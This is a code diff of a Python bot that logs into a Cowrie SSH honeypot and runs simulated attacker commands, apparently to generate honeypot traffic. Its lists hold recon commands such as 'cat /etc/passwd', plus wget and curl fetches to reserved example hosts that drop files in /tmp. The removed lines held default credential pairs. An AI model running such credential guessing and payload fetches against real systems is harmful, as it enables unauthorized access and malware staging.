@@ -1,24 +1,20 @@
-"""SSH post-login recon against Cowrie: log in with a common credential, run one recon command, discard output."""
-import paramiko
+"""SSH post-login recon against Cowrie: log in with a weak account, run one harmless recon command."""
+from bots.common import SSH_ACCOUNTS, ssh_exec, ssh_session
 
 ATTACK_TYPE = "ssh_postlogin"
 DEFAULT_RATE = 0.5
+TARGET_KEYS = ("ssh",)
+EVENTS_PER_ACTION = 2.0  # login + command
 
-CREDS = [("root", "root"), ("admin", "admin"), ("ubuntu", "ubuntu"), ("user", "user")]
-COMMANDS = ["uname -a", "whoami", "cat /etc/passwd", "ps aux", "wget http://example.com/x"]
+COMMANDS = ["uname -a", "whoami", "id", "pwd", "ls", "ls -la /tmp", "cat /etc/passwd", "cat /proc/cpuinfo",
+            "ps aux", "netstat -an", "ifconfig", "free -m", "df -h", "uptime", "w", "last", "crontab -l",
+            "lscpu", "hostname", "cat /etc/issue", "which curl wget", "uname -m; nproc", "history"]
+# Fetches point only at reserved names (RFC 2606), so nothing real is ever downloaded.
+FETCHES = ["wget http://example.com/x", "curl -s http://example.com/setup.sh",
+           "wget -q http://files.example/bot -O /tmp/bot", "curl http://update.example/a -o /tmp/a"]
 
 
 def step(ctx):
-    host, port = ctx.targets["ssh"]
-    username, password = ctx.rng.choice(CREDS)
-    command = ctx.rng.choice(COMMANDS)
-    client = paramiko.SSHClient()
-    client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
-    try:
-        client.connect(host, port=port, username=username, password=password,
-                       timeout=ctx.timeout, allow_agent=False, look_for_keys=False,
-                       banner_timeout=ctx.timeout)
-        _, stdout, _ = client.exec_command(command, timeout=ctx.timeout)
-        stdout.read()  # output is discarded; Cowrie logs the command itself
-    finally:
-        client.close()
+    command = ctx.rng.choice(FETCHES if ctx.rng.random() < 0.15 else COMMANDS)
+    with ssh_session(ctx, *ctx.rng.choice(SSH_ACCOUNTS)) as client:
+        ssh_exec(ctx, client, command)
